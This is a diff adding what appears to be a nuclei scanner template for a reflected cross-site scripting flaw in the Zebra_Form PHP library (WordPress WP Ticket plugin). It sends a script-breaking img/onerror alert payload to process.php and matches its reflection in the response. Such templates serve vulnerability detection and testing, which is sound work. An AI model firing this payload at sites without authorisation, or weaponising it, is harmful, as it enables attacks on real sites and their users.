@@ -1,0 +1,72 @@
+id: wordpress-zebra-form-xss
+name: Zebra_Form PHP Library <= 2.9.8 - Cross-Site Scripting
+author: madrobot
+severity: medium
+description: Zebra_Form PHP library 2.9.8 and prior (which is used by some WordPress plugins) is affected by reflected cross-site scripting vulnerabilities via process.php.
+tags:
+- wordpress
+- xss
+- wp
+- wpscan
+- intrusive
+- vuln
+- nuclei
+references:
+- https://blog.wpscan.com/2021/02/15/zebra-form-xss-wordpress-vulnerability-affects-multiple-plugins.html
+- https://wpscan.com/vulnerability/e4b796fa-3215-43ff-a6aa-71f6e1db25e5
+info:
+  cwe-id: CWE-80
+  cvss-score: 5.4
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+variables:
+  randstr: sq5qLX2iQ7hy9GZy
+requests:
+- raw:
+  - 'GET /wp-content/plugins/wp-ticket/readme.txt HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'POST /wp-content/plugins/wp-ticket/assets/ext/zebraform/process.php?form=%3C/script%3E%3Cimg%20src%20onerror=alert(document.domain)%3E&control=upload HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+
+    Content-Type: multipart/form-data; boundary=---------------------------77916619616724262872902741074
+
+    Origin: null
+
+
+    -----------------------------77916619616724262872902741074
+
+    Content-Disposition: form-data; name="upload"; filename="sq5qLX2iQ7hy9GZy.txt"
+
+    Content-Type: text/plain
+
+    Test
+
+    -----------------------------77916619616724262872902741074--'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - </script><img src onerror=alert(document.domain)>
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    condition: and
+    dsl:
+    - (contains(body_1, "WP Ticket") && contains(body_1, "Tags:"))
